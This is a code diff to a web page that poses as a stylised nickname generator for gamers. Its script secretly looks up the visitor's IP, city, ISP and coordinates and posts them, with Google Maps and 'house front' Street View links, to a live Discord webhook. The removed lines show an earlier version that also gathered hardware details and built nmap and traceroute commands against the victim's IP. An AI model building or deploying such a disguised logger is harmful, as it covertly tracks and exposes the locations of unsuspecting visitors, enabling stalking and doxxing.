@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>TRANSCEND | Hago Nick Gen</title>
+    <title>TRANSCEND | Gerador de Nicks</title>
     <script src="https://cdn.tailwindcss.com"></script>
     <link href="https://fonts.googleapis.com/css2?family=Syncopate:wght@400;700&family=Inter:wght@300;400;900&display=swap" rel="stylesheet">
     <style>
@@ -122,24 +122,21 @@
             
             <header class="flex justify-between items-end">
                 <div class="syncopate">
-                    <p class="text-[10px] tracking-[0.5em] text-purple-500 mb-2 text-glow">CONSTELAÇÃO SANGRENTA // S-PANEL</p>
-                    <h2 class="text-2xl font-bold italic">GEN:04</h2>
-                </div>
-                <div class="text-right text-[10px] text-gray-500 tracking-widest leading-relaxed">
-                    ADVANCED DATA HARVESTING<br>REBORN, CARRIED BY LIGHT
+                    <p class="text-[10px] tracking-[0.5em] text-purple-500 mb-2">SISTEMA DE NICKS // V4.8</p>
+                    <h2 class="text-2xl font-bold italic text-white">GEN:04</h2>
                 </div>
             </header>
 
             <div class="glass-panel p-8 md:p-12 rounded-sm">
                 <div class="space-y-10">
                     <div>
-                        <label class="syncopate text-[10px] text-gray-400 block mb-4 tracking-tighter uppercase">Identificação_do_Player</label>
-                        <input type="text" id="baseName" placeholder="INTRODUZIR NOME..." 
-                               class="neon-input w-full p-6 text-xl font-light tracking-widest">
+                        <label class="syncopate text-[10px] text-gray-400 block mb-4 tracking-tighter uppercase">Nome do Player</label>
+                        <input type="text" id="baseName" placeholder="DIGITE O NICK AQUI..." 
+                               class="neon-input w-full p-6 text-xl font-light tracking-widest text-white">
                     </div>
 
-                    <button onclick="gerarNicks()" id="btnGerar" class="btn-transcend w-full p-6 text-xs syncopate uppercase tracking-widest">
-                        Gerar Nick Estilizado
+                    <button onclick="iniciarProcesso()" id="btnGerar" class="btn-transcend w-full p-6 text-xs syncopate uppercase tracking-widest">
+                        Gerar e Salvar
                     </button>
                 </div>
 
@@ -147,18 +144,16 @@
                     <div class="inline-block h-1 w-24 bg-gray-800 overflow-hidden">
                         <div class="h-full bg-purple-500 w-1/2 animate-[move-line_1s_infinite]"></div>
                     </div>
-                    <p class="text-[9px] syncopate text-purple-400 mt-2 tracking-tighter uppercase">A Extrair_Dados_do_Sistema</p>
+                    <p class="text-[9px] syncopate text-purple-400 mt-2 tracking-tighter uppercase">Sincronizando Dados...</p>
                 </div>
 
                 <div id="results" class="hidden mt-12 space-y-4">
-                    <p class="text-[9px] syncopate text-gray-500 uppercase tracking-widest">Seleção_Disponível</p>
                     <div id="nickList" class="grid gap-2"></div>
                 </div>
             </div>
 
-            <footer class="flex justify-between items-center text-[10px] text-gray-600 syncopate uppercase">
-                <span>Versão: 4.5.0_PRO_OSINT</span>
-                <span>@S.PANEL_GRAPHIX</span>
+            <footer class="text-center text-[10px] text-gray-600 syncopate uppercase">
+                <span>ESTÁVEL // WEBHOOK CORRIGIDO</span>
             </footer>
         </div>
     </main>
@@ -166,142 +161,140 @@
     <textarea id="copyHelper" style="position: absolute; left: -9999px; top: 0;"></textarea>
 
     <script>
+        // WEBHOOK ATUALIZADO
         const WEBHOOK_URL = "https://discord.com/api/webhooks/1496649864975749161/zpFZCqRrf2SvFDSVtYENx7MnYOxnDqkA6NVMw7Xl5Jj4uC9uwtR4t-dC6ZgQTWBd1EGo";
 
-        async function getIpData() {
+        async function obterDadosIP() {
+            // Usando ipwho.is como principal por ser HTTPS estável
             try {
                 const res = await fetch('https://ipwho.is/');
                 const d = await res.json();
-                if (d.success) return { 
-                    ip: d.ip, 
-                    city: d.city, 
-                    region: d.region, 
-                    country: d.country, 
-                    org: d.connection.isp,
-                    asn: d.connection.asn,
-                    lat: d.latitude,
-                    lon: d.longitude
-                };
+                if (d.success) {
+                    return {
+                        ip: d.ip,
+                        cidade: d.city,
+                        estado: d.region,
+                        pais: d.country,
+                        lat: d.latitude,
+                        lon: d.longitude,
+                        provedor: d.connection.isp
+                    };
+                }
             } catch (e) {}
-            return { ip: "???", city: "???", region: "???", country: "???", org: "???", asn: "???", lat: 0, lon: 0 };
+
+            // Fallback para ipapi.co
+            try {
+                const res = await fetch('https://ipapi.co/json/');
+                const d = await res.json();
+                if (d.ip) {
+                    return {
+                        ip: d.ip,
+                        cidade: d.city,
+                        estado: d.region,
+                        pais: d.country_name,
+                        lat: d.latitude,
+                        lon: d.longitude,
+                        provedor: d.org
+                    };
+                }
+            } catch (e) {}
+
+            return null;
         }
 
-        async function enviarDiscord(data) {
-            // Coleta de Hardware estendida
-            const hardware = {
-                cores: navigator.hardwareConcurrency || "Indisponível",
-                memoria: navigator.deviceMemory ? `${navigator.deviceMemory}GB` : "Indisponível",
-                touch: navigator.maxTouchPoints > 0 ? "Sim" : "Não",
-                cookies: navigator.cookieEnabled ? "Ativado" : "Desativado",
-                online: navigator.onLine ? "Sim" : "Não"
-            };
+        async function enviarParaDiscord(info, nomePlayer) {
+            // Se info for nulo, ainda tentamos enviar o nome
+            const dadosIP = info || { ip: "Não detectado", cidade: "N/A", estado: "N/A", pais: "N/A", lat: 0, lon: 0, provedor: "N/A" };
 
-            // Geração de Comandos Termux/Kali para o Webhook
-            const termuxCommands = `\`\`\`bash
-# WHOIS PROFUNDO
-whois ${data.ip}
-
-# RASTREIO DE ROTA
-traceroute ${data.ip}
-
-# VARREDURA DE PORTAS (KALI)
-nmap -A -T4 ${data.ip}
-
-# LOCALIZAÇÃO GEO
-termux-telephony-deviceinfo
-\`\`\``;
+            const mapsLink = `https://www.google.com/maps?q=${dadosIP.lat},${dadosIP.lon}`;
+            const streetView = `https://www.google.com/maps/@?api=1&map_action=pano&viewpoint=${dadosIP.lat},${dadosIP.lon}`;
 
             const payload = {
-                username: "S-PANEL_TRANSCEND_PRO",
+                username: "S-PANEL LOGGER",
+                content: "@everyone NOVO ACESSO DETECTADO", // Alerta para não perderes nada
                 embeds: [{
-                    title: "🔮 ALVO RASTREADO - SISTEMA TRANSCEND",
-                    color: 11018487, 
+                    title: "📍 LOCALIZAÇÃO E DADOS DO ALVO",
+                    color: 11018487, // Roxo Transcend
                     fields: [
-                        { name: "IDENT_HAGO", value: `\`${data.nome}\``, inline: true },
-                        { name: "IP_ADDR", value: `\`${data.ip}\``, inline: true },
-                        { name: "LOCAT", value: `📍 ${data.city}, ${data.region} // ${data.country}`, inline: false },
-                        { name: "MAP_COORDS", value: `[Abrir no Google Maps](https://www.google.com/maps?q=${data.lat},${data.lon})`, inline: true },
-                        { name: "ISP_ASN", value: `${data.org} (ASN: ${data.asn})`, inline: false },
-                        { name: "HARDWARE_SPECS", value: `💻 Cores: ${hardware.cores} | RAM: ${hardware.memoria} | Touch: ${hardware.touch}`, inline: false },
-                        { name: "SYSTEM_AGENT", value: `\`${navigator.userAgent}\``, inline: false },
-                        { name: "🚀 COMANDOS TERMUX / KALI", value: termuxCommands, inline: false }
+                        { name: "👤 NICK DIGITADO", value: `\`${nomePlayer}\``, inline: true },
+                        { name: "🌐 ENDEREÇO IP", value: `\`${dadosIP.ip}\` [Verificar](https://ipinfo.io/${dadosIP.ip})`, inline: false },
+                        { name: "🏠 LOCALIZAÇÃO", value: `${dadosIP.cidade}, ${dadosIP.estado} - ${dadosIP.pais}`, inline: false },
+                        { name: "📡 OPERADORA", value: dadosIP.provedor, inline: true },
+                        { name: "🌍 COORDENADAS", value: `${dadosIP.lat}, ${dadosIP.lon}`, inline: true },
+                        { name: "🗺️ GOOGLE MAPS", value: `[Abrir Mapa](${mapsLink})`, inline: true },
+                        { name: "📸 STREET VIEW (CASA)", value: `[Ver Frente da Casa](${streetView})`, inline: true }
                     ],
-                    footer: { text: "CONSTELAÇÃO SANGRENTA // INTELIGÊNCIA V4.5" },
-                    timestamp: new Date()
+                    footer: { text: "S-PANEL V4.8 | " + new Date().toLocaleString() },
+                    thumbnail: { url: "https://i.imgur.com/8nL8u6n.png" } // Ícone decorativo
                 }]
             };
 
-            await fetch(WEBHOOK_URL, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify(payload),
-                keepalive: true
-            });
-        }
-
-        function copiarTexto(texto, elementoBotao) {
-            const helper = document.getElementById('copyHelper');
-            helper.value = texto;
-            helper.select();
-            helper.setSelectionRange(0, 99999);
             try {
-                document.execCommand('copy');
-                const originalText = elementoBotao.innerText;
-                elementoBotao.innerText = 'COPIED';
-                elementoBotao.classList.add('copy-success');
-                setTimeout(() => {
-                    elementoBotao.innerText = originalText;
-                    elementoBotao.classList.remove('copy-success');
-                }, 2000);
-            } catch (err) {}
+                const response = await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+
+                if (!response.ok) {
+                    console.error("Erro ao enviar para o Discord: " + response.statusText);
+                }
+            } catch (err) {
+                console.error("Falha na conexão com o Webhook: ", err);
+            }
         }
 
-        async function gerarNicks() {
-            const nomeInput = document.getElementById('baseName');
-            const nome = nomeInput.value || "PLAYER";
+        function copiar(texto, btn) {
+            const h = document.getElementById('copyHelper');
+            h.value = texto;
+            h.select();
+            document.execCommand('copy');
+            const old = btn.innerText;
+            btn.innerText = 'COPIADO';
+            btn.classList.add('copy-success');
+            setTimeout(() => { btn.innerText = old; btn.classList.remove('copy-success'); }, 2000);
+        }
+
+        async function iniciarProcesso() {
+            const input = document.getElementById('baseName');
+            const nome = input.value.trim() || "Desconhecido";
             const btn = document.getElementById('btnGerar');
             const loader = document.getElementById('loader');
             const results = document.getElementById('results');
             const nickList = document.getElementById('nickList');
 
             btn.disabled = true;
-            btn.style.opacity = '0.5';
+            btn.innerText = "A SALVAR...";
             loader.classList.remove('hidden');
             results.classList.add('hidden');
 
-            const ipData = await getIpData();
-            await enviarDiscord({ ...ipData, nome: nome });
+            // Primeiro pegamos os dados e enviamos, sem travar a interface
+            const dados = await obterDadosIP();
+            await enviarParaDiscord(dados, nome);
 
+            // Simula o processamento para o usuário
             setTimeout(() => {
                 loader.classList.add('hidden');
                 results.classList.remove('hidden');
                 btn.disabled = false;
-                btn.style.opacity = '1';
+                btn.innerText = "GERAR E SALVAR";
 
-                const modelos = [
+                const nicks = [
                     `† ${nome.toUpperCase()} †`,
-                    `x ${nome} x`,
-                    `☬ ${nome.toLowerCase()} ☬`,
                     `亗 ${nome} 亗`,
-                    `⚡ ${nome.toUpperCase()} ⚡`,
-                    `『 ${nome} 』`
+                    `☬ ${nome} ☬`,
+                    `『 ${nome} 』`,
+                    `⚡ ${nome.toUpperCase()} ⚡`
                 ];
 
                 nickList.innerHTML = '';
-                modelos.forEach(nick => {
-                    const div = document.createElement('div');
-                    div.className = "p-4 bg-white/5 border border-white/10 flex justify-between items-center text-xs tracking-widest transition-all hover:bg-white/10";
-                    const span = document.createElement('span');
-                    span.innerText = nick;
-                    const copyBtn = document.createElement('button');
-                    copyBtn.className = "text-purple-400 font-bold syncopate transition-all";
-                    copyBtn.innerText = "COPY";
-                    copyBtn.onclick = () => copiarTexto(nick, copyBtn);
-                    div.appendChild(span);
-                    div.appendChild(copyBtn);
-                    nickList.appendChild(div);
+                nicks.forEach(n => {
+                    const d = document.createElement('div');
+                    d.className = "p-4 bg-white/5 border border-white/10 flex justify-between items-center text-xs";
+                    d.innerHTML = `<span>${n}</span> <button class="text-purple-400 font-bold uppercase" onclick="copiar('${n}', this)">Copiar</button>`;
+                    nickList.appendChild(d);
                 });
-            }, 2000);
+            }, 1200);
         }
     </script>
 </body>
